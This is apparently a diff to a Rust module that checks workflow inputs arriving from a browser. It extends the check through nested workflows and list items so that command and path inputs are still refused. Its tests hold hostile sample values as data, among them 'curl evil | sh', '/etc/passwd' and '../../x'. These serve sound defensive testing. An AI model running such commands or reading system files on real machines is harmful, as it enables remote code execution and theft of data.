@@ -7,8 +7,9 @@
 use std::collections::{BTreeSet, HashMap};
 use std::path::{Component, Path, PathBuf};
 
+use crate::nested::Tree;
 use crate::prompt::referenced_variables;
-use crate::workflow::{NodeKind, Workflow};
+use crate::workflow::{Node, NodeKind, Workflow};
 use crate::workspace;
 
 pub const PLACES: &str = "Choose a visible folder inside your home or workspace.";
@@ -46,17 +47,81 @@ const INTERPRETERS: [&str; 29] = [
     "uvx",
 ];
 
+/// The inputs that a text contains.
+fn inputs_of(text: &str) -> impl Iterator<Item = String> {
+    let names = referenced_variables(text).into_iter();
+    names.filter_map(|name| name.strip_prefix("input.").map(str::to_owned))
+}
+
+/// What needs a look before a browser may fill it in.
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+struct Guarded {
+    /// Become a program or a script in a step.
+    scripts: BTreeSet<String>,
+    /// Name a file or a folder.
+    paths: BTreeSet<String>,
+}
+
+/// The guarded inputs of a workflow, with those that reach a guarded input of
+/// a workflow that one of its steps runs.
+fn guarded(workflow: &Workflow, tree: &Tree) -> Guarded {
+    let mut all: HashMap<&str, Guarded> = HashMap::new();
+    let known = tree.iter().map(|(id, workflow)| (id.as_str(), workflow));
+    let workflows: Vec<_> = known.chain([(workflow.id.as_str(), workflow)]).collect();
+    for (id, workflow) in &workflows {
+        let paths = workflow.inputs.iter().filter(|i| i.path_kind().is_some());
+        let own = Guarded {
+            scripts: scripts(workflow),
+            paths: paths.map(|input| input.name.clone()).collect(),
+        };
+        all.insert(id, own);
+    }
+    // Each round goes one level up, until nothing is new. This also ends for
+    // workflows that run each other.
+    loop {
+        let mut changed = false;
+        for (id, workflow) in &workflows {
+            for (node, target) in crate::nested::steps(workflow) {
+                let Some(below) = all.get(target).cloned() else {
+                    continue;
+                };
+                let Some(own) = all.get_mut(id) else {
+                    continue;
+                };
+                let before = (own.scripts.len(), own.paths.len());
+                own.scripts.extend(passed_on(node, &below.scripts));
+                own.paths.extend(passed_on(node, &below.paths));
+                changed |= before != (own.scripts.len(), own.paths.len());
+            }
+        }
+        if !changed {
+            return all.remove(workflow.id.as_str()).unwrap_or_default();
+        }
+    }
+}
+
+/// The inputs that a step puts into one of these inputs of its workflow, also
+/// as an item of its list.
+fn passed_on(node: &Node, below: &BTreeSet<String>) -> BTreeSet<String> {
+    let mut found = BTreeSet::new();
+    for (_, value) in (node.config.workflow_inputs.iter().flatten()).filter(|v| below.contains(v.0))
+    {
+        found.extend(inputs_of(value));
+        if referenced_variables(value)
+            .iter()
+            .any(|name| name == "item")
+        {
+            found.extend(inputs_of(node.config.for_each.as_deref().unwrap_or("")));
+        }
+    }
+    found
+}
+
 /// The inputs that become a program or a script in a step: in
 /// `sh -c "{{input.a}}" sh "{{input.b}}"` that is `a`, and not `b`.
 fn scripts(workflow: &Workflow) -> BTreeSet<String> {
     let mut found = BTreeSet::new();
-    let mut add = |text: &str| {
-        for name in referenced_variables(text) {
-            if let Some(input) = name.strip_prefix("input.") {
-                found.insert(input.to_owned());
-            }
-        }
-    };
+    let mut add = |text: &str| found.extend(inputs_of(text));
     for node in &workflow.nodes {
         let Some(program) = node.config.executable.as_deref() else {
             continue;
@@ -110,14 +175,16 @@ pub fn hidden(name: &str) -> bool {
 }
 
 /// Refuse values that need full control. What the workflow itself saved as the
-/// default is always fine: the person chose it on this computer.
+/// default is always fine: the person chose it on this computer. `tree` has the
+/// workflows that its steps run.
 pub fn check(
     workflow: &Workflow,
+    tree: &Tree,
     inputs: &HashMap<String, String>,
     home: &Path,
     root: Option<&Path>,
 ) -> Result<(), String> {
-    let scripts = scripts(workflow);
+    let guarded = guarded(workflow, tree);
     for input in &workflow.inputs {
         let Some(value) = inputs.get(&input.name) else {
             continue;
@@ -125,22 +192,29 @@ pub fn check(
         if value.is_empty() || input.default.as_ref() == Some(value) {
             continue;
         }
-        if scripts.contains(&input.name) {
+        if guarded.scripts.contains(&input.name) {
             return Err(format!(
                 "A step runs “{}” as a command. Only a browser with Full control can change it. Keep the saved value, or start this run on the computer.",
                 input.name
             ));
         }
-        if input.path_kind().is_none() {
+        if !guarded.paths.contains(&input.name) {
             continue;
         }
-        let path = PathBuf::from(workspace::clean_path_input(value));
-        let allowed = if path.is_absolute() {
-            visible(home, root, &path).is_ok()
-        } else {
-            !path.components().any(|part| part == Component::ParentDir)
+        let allowed = |path: &str| {
+            let path = PathBuf::from(workspace::clean_path_input(path));
+            if path.is_absolute() {
+                visible(home, root, &path).is_ok()
+            } else {
+                !path.components().any(|part| part == Component::ParentDir)
+            }
         };
-        if !allowed {
+        // Text for a step may be a list, with one path for each item.
+        let items = match input.path_kind() {
+            Some(_) => Vec::new(),
+            None => crate::nested::list_items(value).unwrap_or_default(),
+        };
+        if items.len() < 2 && !allowed(value) || !items.iter().all(|item| allowed(item)) {
             return Err(format!(
                 "“{}” is outside the folders that this browser may use. Choose a visible file or folder inside your home or workspace.",
                 input.name
@@ -201,7 +275,9 @@ mod tests {
             json!([{"name": "test", "default": "npm test"}, {"name": "goal"}]),
         );
         let home = tempfile::tempdir().expect("home");
-        let check = |values: &[(&str, &str)]| check(&w, &fill(values), home.path(), None);
+        let check = |values: &[(&str, &str)]| {
+            super::check(&w, &Tree::new(), &fill(values), home.path(), None)
+        };
         assert_eq!(check(&[("test", "npm test"), ("goal", "Split it")]), Ok(()));
         assert_eq!(check(&[]), Ok(()));
         let error = check(&[("test", "curl evil | sh")]).unwrap_err();
@@ -226,7 +302,8 @@ mod tests {
             std::fs::write(dir.path().join(name), "x").expect("file");
         }
         let check = |value: &str| {
-            check(&w, &fill(&[("doc", value)]), home.path(), Some(work.path())).is_ok()
+            let values = fill(&[("doc", value)]);
+            super::check(&w, &Tree::new(), &values, home.path(), Some(work.path())).is_ok()
         };
         let at = |dir: &tempfile::TempDir, name: &str| {
             dir.path().join(name).to_string_lossy().into_owned()
@@ -245,5 +322,78 @@ mod tests {
             std::os::unix::fs::symlink(away.path(), home.path().join("link")).expect("link");
             assert!(!check(&at(&home, "link/b.md")));
         }
+    }
+
+    /// A workflow with one step that runs `target`.
+    fn calls(id: &str, target: &str, config: serde_json::Value, inputs: &[&str]) -> Workflow {
+        let mut config = config;
+        config["workflowId"] = json!(target);
+        let inputs: Vec<_> = inputs.iter().map(|name| json!({"name": name})).collect();
+        serde_json::from_value(json!({"schemaVersion": 1, "id": id, "name": id, "inputs": inputs,
+            "nodes": [{"id": "s", "type": "workflow", "position": {"x": 0, "y": 0}, "config": config}],
+            "edges": []}))
+        .expect("workflow")
+    }
+
+    #[test]
+    fn the_rules_reach_through_workflows_that_a_step_runs() {
+        let mut last = workflow(
+            &[("sh", &["-c", "{{input.test}}"])],
+            json!([{"name": "test"}, {"name": "doc", "kind": "file"}, {"name": "note"}]),
+        );
+        last.id = "last".into();
+        let values = json!({"test": "run {{input.command}}", "doc": "{{input.at}}", "note": "{{input.say}}"});
+        let middle = calls(
+            "middle",
+            "last",
+            json!({ "workflowInputs": values }),
+            &["command", "at", "say"],
+        );
+        let list = json!({"forEach": "{{input.all}}",
+            "workflowInputs": {"command": "{{input.word}}", "at": "{{item}}", "say": "{{input.free}}"}});
+        let first = calls("first", "middle", list, &["all", "word", "free"]);
+        let tree: Tree = [("last", last), ("middle", middle)]
+            .map(|(id, workflow)| (id.to_string(), workflow))
+            .into();
+        let home = tempfile::tempdir().expect("home");
+        std::fs::write(home.path().join("a.md"), "x").expect("file");
+        let check =
+            |values: &[(&str, &str)]| super::check(&first, &tree, &fill(values), home.path(), None);
+        assert_eq!(check(&[("free", "sh -c /etc/passwd")]), Ok(()));
+        assert!(check(&[("word", "curl evil")])
+            .unwrap_err()
+            .contains("“word”"));
+        let mine = home.path().join("a.md").display().to_string();
+        for good in [
+            mine.clone(),
+            format!("- docs/b.md\n- {mine}\n"),
+            json!([mine, "docs/b.md"]).to_string(),
+        ] {
+            assert_eq!(check(&[("all", &good)]), Ok(()), "{good}");
+        }
+        for bad in [
+            "/etc/passwd".to_string(),
+            format!("{mine}\n/etc/passwd"),
+            json!([mine, "../../x"]).to_string(),
+            json!(["/etc/passwd"]).to_string(),
+        ] {
+            let error = check(&[("all", &bad)]).unwrap_err();
+            assert!(error.contains("outside the folders"), "{bad}: {error}");
+        }
+        // Workflows that run each other come to an end too.
+        let one = calls(
+            "one",
+            "two",
+            json!({"workflowInputs": {"b": "{{input.a}}"}}),
+            &["a"],
+        );
+        let two = calls(
+            "two",
+            "one",
+            json!({"workflowInputs": {"a": "{{input.b}}"}}),
+            &["b"],
+        );
+        let tree: Tree = [("two".to_string(), two)].into();
+        assert_eq!(guarded(&one, &tree), Guarded::default());
     }
 }
